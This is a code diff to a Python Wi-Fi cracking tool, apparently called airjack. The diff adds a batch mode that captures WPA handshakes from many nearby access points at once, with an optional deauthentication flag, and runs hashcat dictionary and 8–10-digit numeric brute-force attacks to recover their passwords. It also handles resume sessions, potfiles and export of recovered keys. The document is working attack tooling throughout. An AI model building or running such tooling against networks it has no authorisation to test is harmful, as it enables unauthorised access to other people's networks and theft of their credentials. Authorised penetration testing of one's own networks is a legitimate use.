-    def _run_hashcat(self, cmd: List[str]) -> bool:
+    def _run_hashcat(self, cmd: List[str], hashcat_file: Optional[str] = None,
+                     stop_event: Optional[threading.Event] = None, task: Optional[Any] = None,
+                     preempt_event: Optional[threading.Event] = None,
+                     deadline: Optional[float] = None, slice_seconds: Optional[float] = None,
+                     rotate: Optional[Callable[[], bool]] = None) -> bool:
         """Run hashcat with the given command.
         
         Args:
@@ -2116,33 +3058,115 @@ class WiFiCracker:
         Returns:
             bool: True if successful, False otherwise
         """
+        hashcat_file = self.hashcat_file if hashcat_file is None else hashcat_file
+        cmd = list(cmd)
+        batch_directory = self.batch_directory
+        if stop_event is not None and stop_event.is_set():
+            return False
+        if self.batch_mode:
+            cmd += ['--status', '--status-timer', '10']
+        if self.batch_mode and batch_directory:
+            ap_dir = dirname(hashcat_file)
+            session_name = f"airjack-{os.path.basename(batch_directory)}-{os.path.basename(ap_dir)}"
+            if task is not None:
+                session_name += '-' + task.key
+            restore_file = task.restore_file if task is not None else join(ap_dir, 'hashcat.restore')
+            cmd += ['--session', session_name,
+                    '--restore-file-path', restore_file,
+                    '--potfile-path', join(batch_directory, 'hashcat.potfile'),
+                    '--outfile', join(ap_dir, 'recovered.txt'), '--outfile-format', '2']
+
         if self.args.verbose:
             self.log.debug(f"Running command: {' '.join(cmd)}")
             
+        hashcat_process = None
         try:
-            process = subprocess.run(
-                cmd,
-                stdout=subprocess.PIPE if not self.args.verbose else None,
-                stderr=subprocess.PIPE,
-                text=True
-            )
+            if self.batch_mode:
+                def save_launch():
+                    self._active_process = {'session': session_name, 'hash_file': hashcat_file, 'launching': True}
+                    if self._save_offline_state:
+                        self._save_offline_state()
+                def save_process(identity):
+                    self._active_process = dict(identity, session=session_name, hash_file=hashcat_file) if identity else None
+                    if self._save_offline_state:
+                        self._save_offline_state()
+                def save_tick():
+                    if self.offline_scheduler:
+                        with self.offline_scheduler.condition:
+                            self.log.info('Offline queues: %d dictionary APs, %d idle-fallback APs waiting',
+                                          len(self.offline_scheduler._dictionary_candidates()),
+                                          len(self.offline_scheduler._fallback_candidates()))
+                    if self._save_offline_state:
+                        self._save_offline_state()
+                outcome = self.offline_runner.run(
+                    cmd, stop_event=stop_event, preempt_event=preempt_event,
+                    restore_file=restore_file if batch_directory else None,
+                    resume=bool(task and task.resume), deadline=deadline,
+                    slice_seconds=slice_seconds, rotate=rotate,
+                    on_output=lambda line: self.log.info('[hashcat] %s', line),
+                    on_process=save_process if batch_directory else None, on_tick=save_tick,
+                    on_launch=save_launch if batch_directory else None)
+                self.last_hashcat_outcome = outcome
+                self.last_hashcat_returncode = outcome.returncode
+                if outcome.status in ('paused', 'interrupted'):
+                    return outcome.status == 'paused'
+                return_code = outcome.returncode
+                error_output = outcome.error
+                if outcome.status == 'failed':
+                    self.log.error('Hashcat task failed (code %s): %s', return_code, error_output)
+                    return False
+            else:
+                process = subprocess.run(
+                    cmd,
+                    stdout=None if self.args.verbose else subprocess.PIPE,
+                    stderr=subprocess.PIPE,
+                    text=True,
+                )
+                return_code = process.returncode
+                error_output = process.stderr
+            self.last_hashcat_returncode = return_code
+            if (return_code == 1 and self.batch_mode and batch_directory
+                    and exists(join(batch_directory, 'hashcat.potfile'))
+                    and self._export_recovered(hashcat_file)):
+                self.last_hashcat_outcome = TaskOutcome('recovered', return_code)
+                if task is not None:
+                    task.result['recovered_file'] = join(dirname(hashcat_file), 'recovered.txt')
             
-            if process.returncode != 0 and process.returncode != 1:
+            if return_code != 0 and return_code != 1:
                 # Return code 1 is often used by hashcat to indicate normal completion
-                self.log.error(f"Hashcat error (code {process.returncode}): {process.stderr}")
+                self.log.error(f"Hashcat error (code {return_code}): {error_output}")
                 return False
+
+            if return_code == 0 and self.batch_mode and batch_directory:
+                if not self._export_recovered(hashcat_file):
+                    self.last_hashcat_outcome = TaskOutcome('failed', return_code, error='Could not export recovered password')
+                    self.log.error('Could not export recovered passwords')
+                    return False
+                if task is not None:
+                    task.result['recovered_file'] = join(dirname(hashcat_file), 'recovered.txt')
                 
             return True
             
         except Exception as e:
             self.log.error(f"Error running hashcat: {e}")
             return False
+        finally:
+            if hashcat_process is not None and hashcat_process.poll() is None:
+                self._stop_capture_process(hashcat_process)
     
     def cleanup(self) -> None:
         """Clean up sensitive files."""
         if self.args.cleanup:
             sensitive_files = [self.capture_file, self.hashcat_file]
             for file in sensitive_files:
+                if self.batch_mode:
+                    try:
+                        if self.batch_directory is None:
+                            raise ValueError('Batch cleanup has no active run directory')
+                        file = confined_artifact_path(self.batch_directory, file)
+                    except ValueError as error:
+                        self.log.error('Cannot clean up artifact: %s', error)
+                        continue
                 if exists(file):
                     try:
                         os.remove(file)
@@ -2159,9 +3183,17 @@ class WiFiCracker:
         exit_code = 1  # Default to error
 
         try:
+            if self.batch_mode:
+                if self.args.dry_run:
+                    return self.run_batch()
+                if not self.sudo_session.ensure():
+                    return 1
             # Request location permission for WiFi scanning
             if not self.request_location_permission():
                 return 1
+
+            if self.batch_mode:
+                return self.run_batch()
 
             # Scan for networks (with retry loop)
             while True:
@@ -2189,7 +3221,7 @@ class WiFiCracker:
                 return 1
 
             # Crack the capture
-            if not self.crack_capture():
+            if not self.args.capture_only and not self.crack_capture():
                 return 1
 
             # Clean up if requested
@@ -2199,23 +3231,27 @@ class WiFiCracker:
             return exit_code
 
         finally:
-            # Always attempt reconnection if we disconnected
-            if self.saved_ssid:
-                print("\n" + "="*70)
-                print("Reconnect to Original Network")
-                print("="*70)
-                print(f"\nYou were disconnected from: {self.saved_ssid}")
-                print("Would you like to reconnect now? [Y/n]: ", end="", flush=True)
-
-                try:
-                    user_input = input().strip().lower()
-                    # Default to yes if user just presses Enter
-                    if user_input in ['', 'y', 'yes']:
+            try:
+                if self.saved_ssid and not self.args.dry_run:
+                    if self.batch_mode:
+                        self.log.info(f"Restoring original Wi-Fi: {self.saved_ssid}")
                         self.reconnect_to_network(self.saved_ssid)
                     else:
-                        print("Skipping reconnection - you can manually reconnect via System Settings")
-                except (KeyboardInterrupt, EOFError):
-                    print("\nSkipping reconnection - you can manually reconnect via System Settings")
+                        print("\n" + "="*70)
+                        print("Reconnect to Original Network")
+                        print("="*70)
+                        print(f"\nYou were disconnected from: {self.saved_ssid}")
+                        print("Would you like to reconnect now? [Y/n]: ", end="", flush=True)
+                        try:
+                            user_input = input().strip().lower()
+                            if user_input in ['', 'y', 'yes']:
+                                self.reconnect_to_network(self.saved_ssid)
+                            else:
+                                print("Skipping reconnection - you can manually reconnect via System Settings")
+                        except (KeyboardInterrupt, EOFError):
+                            print("\nSkipping reconnection - you can manually reconnect via System Settings")
+            finally:
+                self.sudo_session.close()
 
 
 def setup_argparse() -> argparse.ArgumentParser:
@@ -2243,14 +3279,27 @@ def setup_argparse() -> argparse.ArgumentParser:
                       help='Path to airsnare executable (default: from config or ~/airsnare/src/airsnare)')
     parser.add_argument('--zizzania-path', default=None,
                       help='Path to zizzania executable (default: from config or ~/zizzania/src/zizzania)')
-    parser.add_argument('--capture-tool', choices=['airsnare', 'zizzania'], default=None,
-                      help='Capture backend to use (default: auto; prefers zizzania if present)')
+    parser.add_argument('--capture-tool', choices=['airsnare', 'zizzania', 'tcpdump'], default=None,
+                      help='Capture backend (batch passive default: packet-buffered tcpdump)')
     
     # Network selection
     parser.add_argument('-i', '--interface', default=None,
                       help='Network interface to use (default: from config or auto-detect)')
-    parser.add_argument('-n', '--network-index', type=int, default=None,
+    selection = parser.add_mutually_exclusive_group()
+    selection.add_argument('-n', '--network-index', type=int, default=None,
                       help='Select network by index (skips interactive selection)')
+    selection.add_argument('--batch', nargs='*', type=parse_bssid, metavar='BSSID',
+                      help='Capture same-channel APs together, strongest groups first, and guess offline as hashes arrive; omit BSSIDs to use scan results')
+    parser.add_argument('--resume', nargs='?', const='latest', default=None, metavar='DIR',
+                      help='Resume a batch run; omit DIR for the latest saved run under --output-dir (implies --batch)')
+    parser.add_argument('--exclude-ssid', action='append', default=None, metavar='SSID',
+                      help='Exclude an SSID and its 5G suffix variants from batch mode (default: HUAWEI_WLAN)')
+    parser.add_argument('--output-dir', default=join(BASE_DIR, 'captures'), metavar='DIR',
+                      help='Parent directory for batch runs and default resume lookup (default: project captures/)')
+    parser.add_argument('--rounds', type=nonnegative_rounds, default=None, metavar='COUNT',
+                      help='Maximum batch rounds, rescanning before each round (0: repeat until the time limit, default: 0)')
+    parser.add_argument('--run-hours', type=positive_hours, default=None, metavar='HOURS',
+                      help='Batch scan/capture time limit in hours (default: 24); then finish queued guessing tasks')
 
     # Capture options
     parser.add_argument('-d', '--deauth', action='store_true',
@@ -2259,6 +3308,12 @@ def setup_argparse() -> argparse.ArgumentParser:
                       help='Output capture file (default: from config or capture.pcap)')
     parser.add_argument('--hashcat-file', default=None,
                       help='Output hashcat file (default: from config or capture.hc22000)')
+    parser.add_argument('--capture-timeout', type=positive_seconds, default=None, metavar='SECONDS',
+                      help='Maximum capture time per channel group (default: from config or 600 seconds)')
+    parser.add_argument('--handshake-grace', type=positive_seconds, default=None, metavar='SECONDS',
+                      help='After partial success, switch after SECONDS without a newly completed AP, within the capture timeout')
+    parser.add_argument('--capture-only', action='store_true',
+                      help='Save captures without running password guessing')
     
     # Cracking options
     parser.add_argument('-m', '--mode', type=int, choices=[1, 2, 3], default=None,
@@ -2269,6 +3324,17 @@ def setup_argparse() -> argparse.ArgumentParser:
                       help='Pattern for brute-force attack')
     parser.add_argument('-o', '--optimize', action='store_true',
                       help='Enable hashcat optimization (default: from config or disabled)')
+    fallback = parser.add_mutually_exclusive_group()
+    fallback.add_argument('--no-bruteforce-fallback', dest='bruteforce_fallback', action='store_false', default=None,
+                          help='Disable idle numeric fallback after the batch dictionary is exhausted')
+    fallback.add_argument('--bruteforce-fallback', dest='bruteforce_fallback', action='store_true',
+                          help='Enable dictionary-priority idle numeric fallback (batch dictionary default)')
+    parser.add_argument('--fallback-min-digits', type=positive_seconds, default=None, metavar='COUNT',
+                        help='Minimum numeric fallback length (default: 8, WPA minimum)')
+    parser.add_argument('--fallback-max-digits', type=positive_seconds, default=None, metavar='COUNT',
+                        help='Maximum numeric fallback length (default: 10)')
+    parser.add_argument('--fallback-slice', type=positive_seconds, default=None, metavar='SECONDS',
+                        help='Time slice before rotating same-length fallback tasks (default: 300)')
 
     # Misc options
     parser.add_argument('--auth-timeout', type=int, default=None,
@@ -2316,6 +3382,9 @@ def main() -> int:
         else:
             print(f"Failed to create configuration file at: {args.create_config}")
             return 1
+
+    if args.batch is None and not args.dry_run:
+        check_macos_venv_issue()
     
     try:
         cracker = WiFiCracker(args)
